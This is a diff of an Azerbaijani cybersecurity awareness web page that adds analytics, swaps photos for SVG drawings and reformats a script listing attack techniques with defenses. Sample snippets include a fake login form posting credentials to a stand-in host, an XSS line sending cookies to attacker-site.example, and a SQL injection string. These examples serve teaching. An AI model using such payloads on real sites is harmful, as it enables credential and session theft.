@@ -1,6 +1,16 @@
 <!DOCTYPE html>
 <html lang="az" class="dark">
 <head>
+    <!-- Google tag (gtag.js) -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-H6ZNKE83CV"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+
+      gtag('config', 'G-H6ZNKE83CV');
+    </script>
+
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>KiberAz | Etik Hakerlik və Kibertəhlükəsizlik Portalı</title>
@@ -11,6 +21,7 @@
     <!-- Lucide Icons -->
     <script src="https://unpkg.com/lucide@latest"></script>
     <script>
+        // Tailwind CSS mövzu və şrift konfiqurasiyası
         tailwind.config = {
             darkMode: 'class',
             theme: {
@@ -126,15 +137,23 @@
         </div>
     </section>
 
-    <!-- Əsas Ekranda Küncdə Sabit Məhəmməd Əmin Rəsulzadə Fotosu -->
+    <!-- Əsas Ekranda Küncdə Sabit Məhəmməd Əmin Rəsulzadə Portreti -->
     <div id="rasulzadeCornerWidget" class="fixed bottom-4 right-4 z-30 flex items-center gap-3 p-2.5 pr-4 rounded-2xl bg-white/95 dark:bg-[#111827]/95 backdrop-blur-md border border-slate-300 dark:border-slate-700 shadow-2xl max-w-[280px] sm:max-w-[320px] transition-all hover:scale-[1.02]">
-        <div class="w-14 h-14 sm:w-16 sm:h-16 rounded-xl overflow-hidden shrink-0 border-2 border-emerald-500 shadow-sm bg-slate-800">
-            <img 
-                src="https://upload.wikimedia.org/wikipedia/commons/5/5d/Mammad_Amin_Rasulzade.jpg" 
-                alt="Məhəmməd Əmin Rəsulzadə" 
-                class="w-full h-full object-cover object-top"
-                onerror="this.onerror=null; this.src='https://upload.wikimedia.org/wikipedia/commons/thumb/a/a9/Mammad_Amin_Rasulzade_%281918%29.jpg/440px-Mammad_Amin_Rasulzade_%281918%29.jpg';"
-            />
+        <div class="w-14 h-14 sm:w-16 sm:h-16 rounded-xl overflow-hidden shrink-0 border-2 border-emerald-500 shadow-sm bg-slate-900 flex items-center justify-center">
+            <svg viewBox="0 0 120 120" class="w-full h-full block" role="img" aria-label="Məhəmməd Əmin Rəsulzadə" xmlns="http://www.w3.org/2000/svg">
+                <rect width="120" height="120" fill="#1e293b"/>
+                <rect x="0" y="0" width="120" height="8" fill="#00b5e2"/>
+                <rect x="0" y="8" width="120" height="8" fill="#ef3340"/>
+                <rect x="0" y="16" width="120" height="8" fill="#509e2f"/>
+                <circle cx="60" cy="52" r="18" fill="#e2e8f0"/>
+                <path d="M40 46 C42 32, 78 32, 80 46 C74 41, 46 41, 40 46 Z" fill="#0f172a"/>
+                <circle cx="54" cy="52" r="2" fill="#0f172a"/>
+                <circle cx="66" cy="52" r="2" fill="#0f172a"/>
+                <path d="M51 60 Q60 57 69 60" stroke="#0f172a" stroke-width="2.2" fill="none" stroke-linecap="round"/>
+                <path d="M26 112 C28 84, 42 74, 60 74 C78 74, 92 84, 94 112 Z" fill="#0f172a"/>
+                <polygon points="60,76 54,90 60,104 66,90" fill="#f8fafc"/>
+                <polygon points="58,82 62,82 61,98 59,98" fill="#ef3340"/>
+            </svg>
         </div>
         <div class="min-w-0">
             <p class="text-xs sm:text-sm font-extrabold text-slate-900 dark:text-white truncate">
@@ -352,12 +371,13 @@
                 <!-- Azərbaycan Dövlət Gerbi -->
                 <div class="p-6 rounded-2xl bg-slate-50 dark:bg-[#111827] border border-slate-200 dark:border-slate-800 flex flex-col items-center text-center shadow-sm">
                     <div class="w-36 h-36 sm:w-40 sm:h-40 rounded-full bg-white dark:bg-slate-900 p-3 shadow-md border border-slate-200 dark:border-slate-700 flex items-center justify-center mb-4">
-                        <img 
-                            src="https://upload.wikimedia.org/wikipedia/commons/thumb/6/6b/Emblem_of_Azerbaijan.svg/512px-Emblem_of_Azerbaijan.svg.png" 
-                            alt="Azərbaycan Respublikasının Dövlət Gerbi" 
-                            class="w-full h-full object-contain"
-                            onerror="this.onerror=null; this.src='https://placehold.co/200x200/0f172a/10b981?text=AZ+GERB';"
-                        />
+                        <svg viewBox="0 0 120 120" class="w-full h-full block" role="img" aria-label="Azərbaycan Respublikasının Dövlət Gerbi" xmlns="http://www.w3.org/2000/svg">
+                            <circle cx="60" cy="60" r="54" fill="#0f172a" stroke="#509e2f" stroke-width="4"/>
+                            <circle cx="60" cy="60" r="46" fill="none" stroke="#ef3340" stroke-width="3"/>
+                            <circle cx="60" cy="60" r="38" fill="none" stroke="#00b5e2" stroke-width="3"/>
+                            <polygon points="60,24 66,46 88,42 72,58 88,74 66,70 60,92 54,70 32,74 48,58 32,42 54,46" fill="#f59e0b"/>
+                            <circle cx="60" cy="58" r="10" fill="#ef3340"/>
+                        </svg>
                     </div>
                     <h3 class="text-lg font-bold">Azərbaycan Respublikasının Dövlət Gerbi</h3>
                     <p class="text-xs sm:text-sm text-slate-600 dark:text-slate-400 mt-1">
@@ -368,13 +388,21 @@
 
             <!-- Məhəmməd Əmin Rəsulzadə Portreti və Kəlamı -->
             <div class="max-w-3xl mx-auto p-6 sm:p-8 rounded-3xl bg-gradient-to-br from-slate-100 to-slate-200/70 dark:from-[#111827] dark:to-slate-900 border border-slate-300 dark:border-slate-700/80 shadow-lg flex flex-col sm:flex-row items-center gap-6 text-center sm:text-left">
-                <div class="w-32 h-32 sm:w-36 sm:h-36 rounded-2xl overflow-hidden shrink-0 border-2 border-emerald-500/60 shadow-md bg-slate-800">
-                    <img 
-                        src="https://upload.wikimedia.org/wikipedia/commons/5/5d/Mammad_Amin_Rasulzade.jpg" 
-                        alt="Məhəmməd Əmin Rəsulzadə" 
-                        class="w-full h-full object-cover object-top"
-                        onerror="this.onerror=null; this.src='https://upload.wikimedia.org/wikipedia/commons/thumb/a/a9/Mammad_Amin_Rasulzade_%281918%29.jpg/440px-Mammad_Amin_Rasulzade_%281918%29.jpg';"
-                    />
+                <div class="w-32 h-32 sm:w-36 sm:h-36 rounded-2xl overflow-hidden shrink-0 border-2 border-emerald-500/60 shadow-md bg-slate-900 flex items-center justify-center">
+                    <svg viewBox="0 0 120 120" class="w-full h-full block" role="img" aria-label="Məhəmməd Əmin Rəsulzadə" xmlns="http://www.w3.org/2000/svg">
+                        <rect width="120" height="120" fill="#1e293b"/>
+                        <rect x="0" y="0" width="120" height="8" fill="#00b5e2"/>
+                        <rect x="0" y="8" width="120" height="8" fill="#ef3340"/>
+                        <rect x="0" y="16" width="120" height="8" fill="#509e2f"/>
+                        <circle cx="60" cy="52" r="18" fill="#e2e8f0"/>
+                        <path d="M40 46 C42 32, 78 32, 80 46 C74 41, 46 41, 40 46 Z" fill="#0f172a"/>
+                        <circle cx="54" cy="52" r="2" fill="#0f172a"/>
+                        <circle cx="66" cy="52" r="2" fill="#0f172a"/>
+                        <path d="M51 60 Q60 57 69 60" stroke="#0f172a" stroke-width="2.2" fill="none" stroke-linecap="round"/>
+                        <path d="M26 112 C28 84, 42 74, 60 74 C78 74, 92 84, 94 112 Z" fill="#0f172a"/>
+                        <polygon points="60,76 54,90 60,104 66,90" fill="#f8fafc"/>
+                        <polygon points="58,82 62,82 61,98 59,98" fill="#ef3340"/>
+                    </svg>
                 </div>
                 <div>
                     <span class="inline-block text-xs font-mono font-bold px-2.5 py-1 rounded-md bg-emerald-500/15 text-emerald-700 dark:text-emerald-400 mb-2">
@@ -530,467 +558,475 @@
     </div>
 
     <script>
-        lucide.createIcons();
+        try {
+            // İkonları render edir
+            lucide.createIcons();
 
-        const htmlEl = document.documentElement;
-        const themeToggleBtn = document.getElementById('themeToggle');
-        const themeText = document.getElementById('themeText');
+            // Tema idarəetməsi (Qaranlıq / İşıqlı rejim)
+            const htmlEl = document.documentElement;
+            const themeToggleBtn = document.getElementById('themeToggle');
+            const themeText = document.getElementById('themeText');
 
-        function updateThemeUI() {
-            if (htmlEl.classList.contains('dark')) {
-                themeText.textContent = 'Ağ Rejim';
-            } else {
-                themeText.textContent = 'Qara Rejim';
+            function updateThemeUI() {
+                if (htmlEl.classList.contains('dark')) {
+                    themeText.textContent = 'Ağ Rejim';
+                } else {
+                    themeText.textContent = 'Qara Rejim';
+                }
             }
-        }
 
-        if (localStorage.getItem('kiberaz-theme') === 'light') {
-            htmlEl.classList.remove('dark');
-        } else {
-            htmlEl.classList.add('dark');
-        }
-        updateThemeUI();
-
-        themeToggleBtn.addEventListener('click', () => {
-            htmlEl.classList.toggle('dark');
-            const isDark = htmlEl.classList.contains('dark');
-            localStorage.setItem('kiberaz-theme', isDark ? 'dark' : 'light');
+            if (localStorage.getItem('kiberaz-theme') === 'light') {
+                htmlEl.classList.remove('dark');
+            } else {
+                htmlEl.classList.add('dark');
+            }
             updateThemeUI();
-        });
 
-        function toggleMobileMenu() {
-            const menu = document.getElementById('mobileMenu');
-            menu.classList.toggle('hidden');
-        }
-        document.getElementById('mobileMenuBtn').addEventListener('click', toggleMobileMenu);
+            themeToggleBtn.addEventListener('click', () => {
+                htmlEl.classList.toggle('dark');
+                const isDark = htmlEl.classList.contains('dark');
+                localStorage.setItem('kiberaz-theme', isDark ? 'dark' : 'light');
+                updateThemeUI();
+            });
 
-        const hackTechniques = [
-            {
-                id: 'phishing',
-                category: 'sosial',
-                categoryLabel: 'Sosial Mühəndislik',
-                risk: 'Çox Yüksək',
-                icon: 'fish',
-                title: 'Fişinq (Phishing) Hücumları',
-                shortDesc: 'Saxta bank, sosial şəbəkə və ya dövlət saytlarının surətini yaradaraq istifadəçinin şifrə və kart məlumatlarını ələ keçirmə üsulu.',
-                fullSummary: 'Günümüzdə ən geniş yayılmış kiberhücum növüdür. Hücumçu texniki sistemləri sındırmaq əvəzinə, insan psixologiyasından (tələskənlik, qorxu və ya hədiyyə həvəsi) istifadə edərək istifadəçini öz məlumatlarını könüllü daxil etməyə vadar edir.',
-                steps: [
-                    'Hücumçu məşhur bir bankın, poçt xidmətinin və ya Instagram/WhatsApp giriş səhifəsinin eyni dizaynlı saxta surətini (klonunu) hazırlayır.',
-                    'Orijinal domenə çox bənzəyən saxta domen qeydiyyatdan keçirilir.',
-                    'Hədəf kütləyə SMS, WhatsApp və ya e-poçt vasitəsilə təcili link göndərilir.',
-                    'İstifadəçi linkə daxil olub login, şifrə və ya bank kartı məlumatlarını yazdıqda, məlumatlar birbaşa hücumçunun panelinə düşür.'
-                ],
-                codeExample: `<!-- Saxta giriş formasının işləmə məntiqi (Maarifləndirici nümunə) -->
+            // Mobil menyu funksiyası
+            function toggleMobileMenu() {
+                const menu = document.getElementById('mobileMenu');
+                menu.classList.toggle('hidden');
+            }
+            document.getElementById('mobileMenuBtn').addEventListener('click', toggleMobileMenu);
+
+            // Maarifləndirici kiberhücum texnikaları bazası
+            const hackTechniques = [
+                {
+                    id: 'phishing',
+                    category: 'sosial',
+                    categoryLabel: 'Sosial Mühəndislik',
+                    risk: 'Çox Yüksək',
+                    icon: 'fish',
+                    title: 'Fişinq (Phishing) Hücumları',
+                    shortDesc: 'Saxta bank, sosial şəbəkə və ya dövlət saytlarının surətini yaradaraq istifadəçinin şifrə və kart məlumatlarını ələ keçirmə üsulu.',
+                    fullSummary: 'Günümüzdə ən geniş yayılmış kiberhücum növüdür. Hücumçu texniki sistemləri sındırmaq əvəzinə, insan psixologiyasından (tələskənlik, qorxu və ya hədiyyə həvəsi) istifadə edərək istifadəçini öz məlumatlarını könüllü daxil etməyə vadar edir.',
+                    steps: [
+                        'Hücumçu məşhur bir bankın, poçt xidmətinin və ya Instagram/WhatsApp giriş səhifəsinin eyni dizaynlı saxta surətini (klonunu) hazırlayır.',
+                        'Orijinal domenə çox bənzəyən saxta domen qeydiyyatdan keçirilir.',
+                        'Hədəf kütləyə SMS, WhatsApp və ya e-poçt vasitəsilə təcili link göndərilir.',
+                        'İstifadəçi linkə daxil olub login, şifrə və ya bank kartı məlumatlarını yazdıqda, məlumatlar birbaşa hücumçunun panelinə düşür.'
+                    ],
+                    codeExample: `<!-- Saxta giriş formasının işləmə məntiqi (Maarifləndirici nümunə) -->
 <form action="https://saxta-server.example/log-credentials" method="POST">
   <input type="text" name="istifadeci_adi" placeholder="İstifadəçi adı" required />
   <input type="password" name="sifre" placeholder="Şifrəniz" required />
   <button type="submit">Daxil ol</button>
 </form>`,
-                defenses: [
-                    'Brauzerin ünvan sətrindəki domen adını hərf-hərf yoxlayın.',
-                    'İki faktorlu autentifikasiyanı (2FA) mütləq aktivləşdirin.',
-                    'Naməlum nömrələrdən gələn SMS və WhatsApp linklərinə klikləməyin.'
-                ]
-            },
-            {
-                id: 'sqli',
-                category: 'veb',
-                categoryLabel: 'Veb Boşluqları',
-                risk: 'Kritik',
-                icon: 'database',
-                title: 'SQL Injection (SQL İnyeksiyası)',
-                shortDesc: 'Veb-saytların giriş və axtarış xanalarına zərərli SQL sorğuları yeridərək verilənlər bazasını ələ keçirmək.',
-                fullSummary: 'SQL Injection veb-tətbiqin istifadəçidən gələn məlumatları düzgün yoxlamaması nəticəsində yaranır. Bu boşluq vasitəsilə hücumçu verilənlər bazasındakı məlumatları oxuya, dəyişə və ya silə bilər.',
-                steps: [
-                    'Hücumçu veb-saytda istifadəçi daxiletmə sahələrini müəyyən edir.',
-                    'Giriş xanasına xüsusi simvollar daxil edərək saytın SQL xətası verib-vermədiyini yoxlayır.',
-                    'Məntiqi ifadələrlə şifrə yoxlamasını keçir.',
-                    'Sorğular vasitəsilə bazadakı cədvəl adlarını və məlumatları oxuyur.'
-                ],
-                codeExample: `-- Zəif kodlanmış arxa plan sorğusu:
+                    defenses: [
+                        'Brauzerin ünvan sətrindəki domen adını hərf-hərf yoxlayın.',
+                        'İki faktorlu autentifikasiyanı (2FA) mütləq aktivləşdirin.',
+                        'Naməlum nömrələrdən gələn SMS və WhatsApp linklərinə klikləməyin.'
+                    ]
+                },
+                {
+                    id: 'sqli',
+                    category: 'veb',
+                    categoryLabel: 'Veb Boşluqları',
+                    risk: 'Kritik',
+                    icon: 'database',
+                    title: 'SQL Injection (SQL İnyeksiyası)',
+                    shortDesc: 'Veb-saytların giriş və axtarış xanalarına zərərli SQL sorğuları yeridərək verilənlər bazasını ələ keçirmək.',
+                    fullSummary: 'SQL Injection veb-tətbiqin istifadəçidən gələn məlumatları düzgün yoxlamaması nəticəsində yaranır. Bu boşluq vasitəsilə hücumçu verilənlər bazasındakı məlumatları oxuya, dəyişə və ya silə bilər.',
+                    steps: [
+                        'Hücumçu veb-saytda istifadəçi daxiletmə sahələrini müəyyən edir.',
+                        'Giriş xanasına xüsusi simvollar daxil edərək saytın SQL xətası verib-vermədiyini yoxlayır.',
+                        'Məntiqi ifadələrlə şifrə yoxlamasını keçir.',
+                        'Sorğular vasitəsilə bazadakı cədvəl adlarını və məlumatları oxuyur.'
+                    ],
+                    codeExample: `-- Zəif kodlanmış arxa plan sorğusu:
 SELECT * FROM users WHERE username = '$input_user' AND password = '$input_pass';
 
 -- Hücumçunun daxil etdiyi ifadə: ' OR '1'='1
 SELECT * FROM users WHERE username = '' OR '1'='1' AND password = '';`,
-                defenses: [
-                    'Proqramlaşdırmada mütləq Prepared Statements (Parametrləşdirilmiş sorğular) istifadə edin.',
-                    'İstifadəçidən gələn bütün məlumatları server tərəfində validasiya edin.',
-                    'Veb Tətbiq Firewall-u (WAF) quraşdırın.'
-                ]
-            },
-            {
-                id: 'xss',
-                category: 'veb',
-                categoryLabel: 'Veb Boşluqları',
-                risk: 'Yüksək',
-                icon: 'code',
-                title: 'XSS (Cross-Site Scripting)',
-                shortDesc: 'Saytın rəy və ya profil bölmələrinə zərərli JavaScript kodu yerləşdirərək digər istifadəçilərin sessiyasını oğurlamaq.',
-                fullSummary: 'XSS hücumu zamanı hücumçu sayta daxil olan digər istifadəçilərin brauzerini hədəf alır. Sayt daxil edilən HTML/JS kodunu təmizləmədən səhifədə göstərdikdə bu boşluq yaranır.',
-                steps: [
-                    'Hücumçu saytda şərh yazma və ya profil adı dəyişmə bölməsində mətnin HTML kimi emal edildiyini aşkarlayır.',
-                    'Mətn yerinə zərərli JavaScript kodu yazaraq yadda saxlayır.',
-                    'Başqa bir istifadəçi həmin səhifəni açdıqda, brauzer bu kodu saytın öz kodu kimi icra edir.',
-                    'Zərərli skript istifadəçinin sessiya məlumatlarını kənar ünvana göndərir.'
-                ],
-                codeExample: `<!-- Şərh bölməsinə yerləşdirilən zərərli kod nümunəsi -->
+                    defenses: [
+                        'Proqramlaşdırmada mütləq Prepared Statements (Parametrləşdirilmiş sorğular) istifadə edin.',
+                        'İstifadəçidən gələn bütün məlumatları server tərəfində validasiya edin.',
+                        'Veb Tətbiq Firewall-u (WAF) quraşdırın.'
+                    ]
+                },
+                {
+                    id: 'xss',
+                    category: 'veb',
+                    categoryLabel: 'Veb Boşluqları',
+                    risk: 'Yüksək',
+                    icon: 'code',
+                    title: 'XSS (Cross-Site Scripting)',
+                    shortDesc: 'Saytın rəy və ya profil bölmələrinə zərərli JavaScript kodu yerləşdirərək digər istifadəçilərin sessiyasını oğurlamaq.',
+                    fullSummary: 'XSS hücumu zamanı hücumçu sayta daxil olan digər istifadəçilərin brauzerini hədəf alır. Sayt daxil edilən HTML/JS kodunu təmizləmədən səhifədə göstərdikdə bu boşluq yaranır.',
+                    steps: [
+                        'Hücumçu saytda şərh yazma və ya profil adı dəyişmə bölməsində mətnin HTML kimi emal edildiyini aşkarlayır.',
+                        'Mətn yerinə zərərli JavaScript kodu yazaraq yadda saxlayır.',
+                        'Başqa bir istifadəçi həmin səhifəni açdıqda, brauzer bu kodu saytın öz kodu kimi icra edir.',
+                        'Zərərli skript istifadəçinin sessiya məlumatlarını kənar ünvana göndərir.'
+                    ],
+                    codeExample: `<!-- Şərh bölməsinə yerləşdirilən zərərli kod nümunəsi -->
 <script>
   fetch('https://attacker-site.example/steal?cookie=' + document.cookie);
 <\/script>`,
-                defenses: [
-                    'İstifadəçi məlumatlarını ekrana çıxararkən HTML Escape tətbiq edin.',
-                    'Sessiya kukilərinə "HttpOnly" və "Secure" bayraqları əlavə edin.',
-                    'Content Security Policy (CSP) başlıqlarını aktivləşdirin.'
-                ]
-            },
-            {
-                id: 'mitm',
-                category: 'sebeke',
-                categoryLabel: 'Şəbəkə Hücumları',
-                risk: 'Yüksək',
-                icon: 'wifi',
-                title: 'MITM (Ortadakı Adam Hücumu)',
-                shortDesc: 'İctimai Wi-Fi şəbəkələrində istifadəçi ilə internet arasındakı məlumat axınını gizlicə dinləmə və dəyişdirmə.',
-                fullSummary: 'Man-in-the-Middle (MITM) hücumunda kiber cinayətkar istifadəçi ilə qoşulduğu router arasına girərək şəbəkə trafikini öz cihazı üzərindən keçirir.',
-                steps: [
-                    'Hücumçu ictimai yerlərdə şifrəsiz Wi-Fi şəbəkəsi yaradır və ya mövcud şəbəkəyə qoşulur.',
-                    'Şəbəkə cihazlarına özünü vasitəçi kimi təqdim edir.',
-                    'Qurbanın göndərdiyi və aldığı şəbəkə paketləri hücumçunun cihazından keçir.',
-                    'Şifrələnməmiş məlumatlar açıq şəkildə oxunur.'
-                ],
-                codeExample: `[Qurban Cihazı] ---> [Hücumçunun Cihazı (Paketləri oxuyur)] ---> [Wi-Fi Router]`,
-                defenses: [
-                    'İctimai yerlərdə şifrəsiz Wi-Fi şəbəkələrinə qoşulmaqdan çəkinin.',
-                    'Yalnız HTTPS protokolu olan saytlardan istifadə edin.',
-                    'Açıq şəbəkələrdə etibarlı VPN işlədin.'
-                ]
-            },
-            {
-                id: 'ransomware',
-                category: 'sebeke',
-                categoryLabel: 'Zərərli Proqramlar',
-                risk: 'Kritik',
-                icon: 'lock',
-                title: 'Ransomware (Fidyə Proqramları)',
-                shortDesc: 'Kompüterdəki bütün şəxsi faylları və sənədləri şifrələyərək açar qarşılığında pul tələb edən viruslar.',
-                fullSummary: 'Ransomware sistemə daxil olduqdan sonra faylları şifrələyir və açmaq üçün fidyə tələb edir.',
-                steps: [
-                    'Zərərli proqram saxta fayl və ya lisenziyasız proqram vasitəsilə kompüterə düşür.',
-                    'Arxa planda işə düşüb ehtiyat nüsxələri məhdudlaşdırmağa çalışır.',
-                    'Şəkil, video və sənəd fayllarını şifrələyir.',
-                    'Ekranda ödəniş tələb edən xəbərdarlıq göstərir.'
-                ],
-                codeExample: `1. Hədəf qovluqları skan et
+                    defenses: [
+                        'İstifadəçi məlumatlarını ekrana çıxararkən HTML Escape tətbiq edin.',
+                        'Sessiya kukilərinə "HttpOnly" və "Secure" bayraqları əlavə edin.',
+                        'Content Security Policy (CSP) başlıqlarını aktivləşdirin.'
+                    ]
+                },
+                {
+                    id: 'mitm',
+                    category: 'sebeke',
+                    categoryLabel: 'Şəbəkə Hücumları',
+                    risk: 'Yüksək',
+                    icon: 'wifi',
+                    title: 'MITM (Ortadakı Adam Hücumu)',
+                    shortDesc: 'İctimai Wi-Fi şəbəkələrində istifadəçi ilə internet arasındakı məlumat axınını gizlicə dinləmə və dəyişdirmə.',
+                    fullSummary: 'Man-in-the-Middle (MITM) hücumunda kiber cinayətkar istifadəçi ilə qoşulduğu router arasına girərək şəbəkə trafikini öz cihazı üzərindən keçirir.',
+                    steps: [
+                        'Hücumçu ictimai yerlərdə şifrəsiz Wi-Fi şəbəkəsi yaradır və ya mövcud şəbəkəyə qoşulur.',
+                        'Şəbəkə cihazlarına özünü vasitəçi kimi təqdim edir.',
+                        'Qurbanın göndərdiyi və aldığı şəbəkə paketləri hücumçunun cihazından keçir.',
+                        'Şifrələnməmiş məlumatlar açıq şəkildə oxunur.'
+                    ],
+                    codeExample: `[Qurban Cihazı] ---> [Hücumçunun Cihazı (Paketləri oxuyur)] ---> [Wi-Fi Router]`,
+                    defenses: [
+                        'İctimai yerlərdə şifrəsiz Wi-Fi şəbəkələrinə qoşulmaqdan çəkinin.',
+                        'Yalnız HTTPS protokolu olan saytlardan istifadə edin.',
+                        'Açıq şəbəkələrdə etibarlı VPN işlədin.'
+                    ]
+                },
+                {
+                    id: 'ransomware',
+                    category: 'sebeke',
+                    categoryLabel: 'Zərərli Proqramlar',
+                    risk: 'Kritik',
+                    icon: 'lock',
+                    title: 'Ransomware (Fidyə Proqramları)',
+                    shortDesc: 'Kompüterdəki bütün şəxsi faylları və sənədləri şifrələyərək açar qarşılığında pul tələb edən viruslar.',
+                    fullSummary: 'Ransomware sistemə daxil olduqdan sonra faylları şifrələyir və açmaq üçün fidyə tələb edir.',
+                    steps: [
+                        'Zərərli proqram saxta fayl və ya lisenziyasız proqram vasitəsilə kompüterə düşür.',
+                        'Arxa planda işə düşüb ehtiyat nüsxələri məhdudlaşdırmağa çalışır.',
+                        'Şəkil, video və sənəd fayllarını şifrələyir.',
+                        'Ekranda ödəniş tələb edən xəbərdarlıq göstərir.'
+                    ],
+                    codeExample: `1. Hədəf qovluqları skan et
 2. Faylları şifrələ və uzantısını dəyiş
 3. Fidyə tələb edən bildiriş göstər`,
-                defenses: [
-                    'Vacib fayllarınızın mütəmadi olaraq xarici diskdə ehtiyat nüsxəsini saxlayın.',
-                    'Naməlum mənbələrdən pirat proqramlar yükləməyin.',
-                    'Antivirus qorunmasını həmişə aktiv saxlayın.'
-                ]
-            },
-            {
-                id: 'bruteforce',
-                category: 'sosial',
-                categoryLabel: 'Şifrə Hücumları',
-                risk: 'Orta',
-                icon: 'key',
-                title: 'Brute Force və Credential Stuffing',
-                shortDesc: 'Avtomatlaşdırılmış proqramlarla şifrə kombinasiyalarını sınayaraq hesaba daxil olma üsulu.',
-                fullSummary: 'Sadə və ya təkrarlanan şifrələrin avtomatik sınaqlarla tapılması üsuludur.',
-                steps: [
-                    'Hücumçu şifrə siyahısı (Wordlist) hazırlayır.',
-                    'Giriş səhifəsinə avtomatik sorğular göndərir.',
-                    'Cəhd limiti olmadıqda sınaqları davam etdirir.',
-                    'Uyğun şifrə tapıldıqda hesaba giriş əldə edilir.'
-                ],
-                codeExample: `sifrelər = ["123456", "baku2025", "azerbaycan123"]
+                    defenses: [
+                        'Vacib fayllarınızın mütəmadi olaraq xarici diskdə ehtiyat nüsxəsini saxlayın.',
+                        'Naməlum mənbələrdən pirat proqramlar yükləməyin.',
+                        'Antivirus qorunmasını həmişə aktiv saxlayın.'
+                    ]
+                },
+                {
+                    id: 'bruteforce',
+                    category: 'sosial',
+                    categoryLabel: 'Şifrə Hücumları',
+                    risk: 'Orta',
+                    icon: 'key',
+                    title: 'Brute Force və Credential Stuffing',
+                    shortDesc: 'Avtomatlaşdırılmış proqramlarla şifrə kombinasiyalarını sınayaraq hesaba daxil olma üsulu.',
+                    fullSummary: 'Sadə və ya təkrarlanan şifrələrin avtomatik sınaqlarla tapılması üsuludur.',
+                    steps: [
+                        'Hücumçu şifrə siyahısı (Wordlist) hazırlayır.',
+                        'Giriş səhifəsinə avtomatik sorğular göndərir.',
+                        'Cəhd limiti olmadıqda sınaqları davam etdirir.',
+                        'Uyğun şifrə tapıldıqda hesaba giriş əldə edilir.'
+                    ],
+                    codeExample: `sifrelər = ["123456", "baku2025", "azerbaycan123"]
 for sifre in sifrelər:
     if giris_yoxla("admin", sifre) == "UGURLU":
         print("Tapıldı:", sifre)
         break`,
-                defenses: [
-                    'Ən azı 12 simvoldan ibarət mürəkkəb şifrələr yaradın.',
-                    'Hər sayt üçün fərqli şifrə istifadə edin.',
-                    '2FA və giriş cəhdi limitindən istifadə edin.'
-                ]
-            },
-            {
-                id: 'ddos',
-                category: 'sebeke',
-                categoryLabel: 'Şəbəkə Hücumları',
-                risk: 'Yüksək',
-                icon: 'server-crash',
-                title: 'DDoS Hücumları (Xidmətdən İmtina)',
-                shortDesc: 'Çoxsaylı cihazdan eyni anda sorğu göndərərək veb-sayt və ya serveri çökdürmək.',
-                fullSummary: 'Serverin resurslarını həddindən artıq yükləyərək xidməti əlçatmaz etmək hücumudur.',
-                steps: [
-                    'Çoxsaylı yoluxmuş cihazlardan ibarət şəbəkə (Botnet) formalaşdırılır.',
-                    'Hədəf serverin IP ünvanına eyni anda sorğular yönəldilir.',
-                    'Server sorğuları emal etməkdə çətinlik çəkir.',
-                    'Sayt istifadəçilər üçün açılmır.'
-                ],
-                codeExample: `[Bot 1] --\\\n[Bot 2] ---> [Hədəf Server] ---> Resurslar dolur -> Xidmət dayanır`,
-                defenses: [
-                    'Cloudflare kimi DDoS müdafiə xidmətlərindən istifadə edin.',
-                    'IP başına sorğu limiti (Rate Limiting) qoyun.',
-                    'Firewall filtrlərindən yararlanın.'
-                ]
-            },
-            {
-                id: 'keylogger',
-                category: 'sosial',
-                categoryLabel: 'Casus Proqramlar',
-                risk: 'Çox Yüksək',
-                icon: 'keyboard',
-                title: 'Keylogger (Klaviatura İzləyiciləri)',
-                shortDesc: 'Klaviaturada basılan düymələri gizlicə qeydə alan casus proqram və ya cihaz.',
-                fullSummary: 'İstifadəçinin yazdığı simvolları qeydə alaraq şifrə və məlumatları ələ keçirmə mexanizmidir.',
-                steps: [
-                    'Zərərli fayl vasitəsilə sistemə yerləşdirilir.',
-                    'Klaviatura hadisələrini izləməyə başlayır.',
-                    'Basılan düymələri qeyd edir.',
-                    'Toplanmış məlumatı kənar ünvana göndərir.'
-                ],
-                codeExample: `funksiya klaviatura_dinle(duyme):
+                    defenses: [
+                        'Ən azı 12 simvoldan ibarət mürəkkəb şifrələr yaradın.',
+                        'Hər sayt üçün fərqli şifrə istifadə edin.',
+                        '2FA və giriş cəhdi limitindən istifadə edin.'
+                    ]
+                },
+                {
+                    id: 'ddos',
+                    category: 'sebeke',
+                    categoryLabel: 'Şəbəkə Hücumları',
+                    risk: 'Yüksək',
+                    icon: 'server-crash',
+                    title: 'DDoS Hücumları (Xidmətdən İmtina)',
+                    shortDesc: 'Çoxsaylı cihazdan eyni anda sorğu göndərərək veb-sayt və ya serveri çökdürmək.',
+                    fullSummary: 'Serverin resurslarını həddindən artıq yükləyərək xidməti əlçatmaz etmək hücumudur.',
+                    steps: [
+                        'Çoxsaylı yoluxmuş cihazlardan ibarət şəbəkə (Botnet) formalaşdırılır.',
+                        'Hədəf serverin IP ünvanına eyni anda sorğular yönəldilir.',
+                        'Server sorğuları emal etməkdə çətinlik çəkir.',
+                        'Sayt istifadəçilər üçün açılmır.'
+                    ],
+                    codeExample: `[Bot 1] --\\\n[Bot 2] ---> [Hədəf Server] ---> Resurslar dolur -> Xidmət dayanır`,
+                    defenses: [
+                        'Cloudflare kimi DDoS müdafiə xidmətlərindən istifadə edin.',
+                        'IP başına sorğu limiti (Rate Limiting) qoyun.',
+                        'Firewall filtrlərindən yararlanın.'
+                    ]
+                },
+                {
+                    id: 'keylogger',
+                    category: 'sosial',
+                    categoryLabel: 'Casus Proqramlar',
+                    risk: 'Çox Yüksək',
+                    icon: 'keyboard',
+                    title: 'Keylogger (Klaviatura İzləyiciləri)',
+                    shortDesc: 'Klaviaturada basılan düymələri gizlicə qeydə alan casus proqram və ya cihaz.',
+                    fullSummary: 'İstifadəçinin yazdığı simvolları qeydə alaraq şifrə və məlumatları ələ keçirmə mexanizmidir.',
+                    steps: [
+                        'Zərərli fayl vasitəsilə sistemə yerləşdirilir.',
+                        'Klaviatura hadisələrini izləməyə başlayır.',
+                        'Basılan düymələri qeyd edir.',
+                        'Toplanmış məlumatı kənar ünvana göndərir.'
+                    ],
+                    codeExample: `funksiya klaviatura_dinle(duyme):
     jurnal.yaz(duyme)`,
-                defenses: [
-                    'Password Manager istifadə edin.',
-                    'Ekran klaviaturasından yararlanın.',
-                    'Antivirus və sistem yoxlamaları aparın.'
-                ]
-            },
-            {
-                id: 'dnsspoofing',
-                category: 'sebeke',
-                categoryLabel: 'Şəbəkə Hücumları',
-                risk: 'Yüksək',
-                icon: 'globe-lock',
-                title: 'DNS Spoofing (DNS Zəhərlənməsi)',
